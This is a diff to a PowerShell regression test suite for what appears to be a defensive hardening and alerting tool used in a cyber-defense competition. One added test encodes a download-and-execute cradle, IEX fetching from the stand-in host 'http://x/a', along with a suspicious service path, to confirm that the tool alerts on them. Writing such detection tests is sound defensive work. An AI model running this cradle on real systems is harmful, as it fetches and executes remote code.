@@ -1,4 +1,4 @@
-<#
+﻿<#
   Portable regression tests: run on any Windows machine with Windows PowerShell 5.1, NOT on a live scored DC.
       powershell -ExecutionPolicy Bypass -File .\tests\Test-BulwarkPortable.ps1
   AD, GPO, firewall and account cmdlets are replaced by mocks inside the module, every test uses its own temporary data
@@ -201,7 +201,7 @@ T 'protected service account created after drop flag is NOT selected by default 
     $p = @(& $m { Get-BwAccountPolicy (Get-BwContext) })
     $svc = $p | Where-Object user -eq 'svc-backup'; $new = $p | Where-Object user -eq 'newuser'; $sc = $p | Where-Object user -eq 'svc-ccdc-scoring'; $me = $p | Where-Object user -eq $env:USERNAME
     if ($svc.default -or !$svc.explicit -or !$svc.isNew) { "svc-backup default=$($svc.default) explicit=$($svc.explicit) isNew=$($svc.isNew)" }
-    elseif (!$new.default) { 'plain new account not selected by default' } elseif ($sc.default) { 'scoring account selected' } elseif (!$me.blocked) { 'current user not blocked' } else { $true }
+    elseif (!$new.default) { 'plain new account not selected by default' } elseif ($sc.default) { 'scoring account selected' } elseif ($me.default -or !$me.explicit) { 'current user not explicit-only (must never be in the default set)' } else { $true }
 }
 T 'rotation enforces the policy server-side and writes the recovery ledger before each reset' {
     $m = New-TestModule -Dc; Set-TestUsers $m
@@ -388,6 +388,39 @@ T 'release checker: deleted, modified and added files are all caught; profile ed
     & powershell.exe -NoProfile -ExecutionPolicy Bypass -File "$tmp\tools\Test-BulwarkRelease.ps1" -Root $tmp -Quiet; $code = $LASTEXITCODE
     if (!$ok.ok) { "clean copy failed: $($ok.problems -join ';')" } elseif ($p -notmatch 'MISSING: engine/b.ps1' -or $p -notmatch 'MODIFIED: engine/a.ps1' -or $p -notmatch 'UNEXPECTED: engine/c.ps1') { "problems: $p" }
     elseif ($p -match 'profile') { 'profile edit treated as tampering' } elseif ($code -ne 1) { "exit code $code" } else { $true }
+}
+
+# ======================================================================== operator feedback (alert noise, empty fixes, who is who)
+T 'expected activity: scorer WinRM command is quiet; download cradle and unknown service still alert' {
+    $m = New-TestModule
+    $enc = { param($t) [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($t)) }
+    $r = & $m { param($e1, $e2) $script:BwAlertScorers = @('easypcr')
+        @((Get-BwExpectedActivity 'EXEC-ENCODED-PS' @{ commandLine = "powershell.exe -EncodedCommand $e1"; parent = 'C:\Windows\System32\winrshost.exe'; user = 'AD\someone' }),
+          (Get-BwExpectedActivity 'EXEC-ENCODED-PS' @{ commandLine = "powershell.exe -enc $e2"; parent = 'C:\Windows\System32\winrshost.exe'; user = 'AD\easypcr' }),
+          (Get-BwExpectedActivity 'SERVICE-NEW' @{ service = 'evilsvc'; path = 'C:\Users\Public\x.exe' }),
+          (Get-BwExpectedActivity 'SERVICE-NEW' @{ service = 'CDPUserSvc_4a1b2'; path = 'C:\Windows\system32\svchost.exe -k UnistackSvcGroup' }),
+          (Get-BwExpectedActivity 'FIREWALL-RULE-ADDED' @{ rule = '@{Microsoft.Windows.StartMenuExperienceHost_10.0}' })) } (& $enc '$ProgressPreference = ''SilentlyContinue'';hostname') (& $enc 'IEX (New-Object Net.WebClient).DownloadString(''http://x/a'')')
+    if (!$r[0]) { 'scorer hostname command alerted' } elseif ($r[1]) { "download cradle hidden: $($r[1])" } elseif ($r[2]) { "unknown service hidden: $($r[2])" } elseif (!$r[3]) { 'per-user service alerted' } elseif (!$r[4]) { 'package firewall rule alerted' } else { $true }
+}
+T 'fix with no data on a non-failing check is a noop (never runs over nothing)' {
+    $m = New-TestModule -Dc; Set-FakeProbes $m $true
+    & $m { $script:Checks.Add(@{ Id = 'TEST-EMPTY'; Title = 't'; Category = 'Test'; Severity = 'low'; Phase = 2; Scoring = 'none'; ScoringNote = ''; Attack = @(); Description = ''; Manual = ''; Irreversible = $false; Review = $false; Reboot = $false; FixLabel = 'x'
+            Test = { New-BwResult -Status warn -Summary 'nothing found' }; Fix = { param($Ctx, $Result) foreach ($p in @($Result.data)) { $global:BwTestRan = "ran on [$p]" } } }) | Out-Null }
+    $global:BwTestRan = $null
+    $e = & $m { Invoke-BwFix 'TEST-EMPTY' }
+    $nd = & $m { (New-BwResult -Status pass -Summary 'x').data }
+    if ($global:BwTestRan) { $global:BwTestRan } elseif ($e.outcome -ne 'noop') { "outcome $($e.outcome)" } elseif (@($nd).Count -ne 0) { 'null data became one item' } else { $true }
+}
+T 'live view: team, scorer and computer are known; an outside address and a stranger account are not' {
+    $m = New-TestModule
+    $r = & $m {
+        $who = [ordered]@{ nets = @('172.20.240.0/24'); scorerIps = @('172.31.21.1'); infra = @('172.20.240.254'); scorers = @('easypcr'); candidates = @('jdoe'); team = @('howard.john', 'administrator') }
+        @((Get-BwIpClass $who '172.20.240.50'), (Get-BwIpClass $who '172.31.21.1'), (Get-BwIpClass $who '172.20.240.254'), (Get-BwIpClass $who '10.66.6.6'),
+          (Get-BwUserClass $who 'AD\EASYPCR'), (Get-BwUserClass $who 'jdoe@ad.ccdc.test'), (Get-BwUserClass $who 'AD\CCDC-AD$'), (Get-BwUserClass $who 'AD\howard.john'), (Get-BwUserClass $who 'AD\redteam'))
+    }
+    $want = 'team', 'scorer', 'team-infra', 'unknown', 'scorer', 'scorer-candidate', 'computer', 'team', 'unknown'
+    $bad = @(for ($i = 0; $i -lt $want.Count; $i++) { if ($r[$i] -ne $want[$i]) { "#${i}: $($r[$i]) (want $($want[$i]))" } })
+    if ($bad.Count) { $bad -join '; ' } else { $true }
 }
 
 Remove-Item $regKey -Recurse -Force -ErrorAction SilentlyContinue
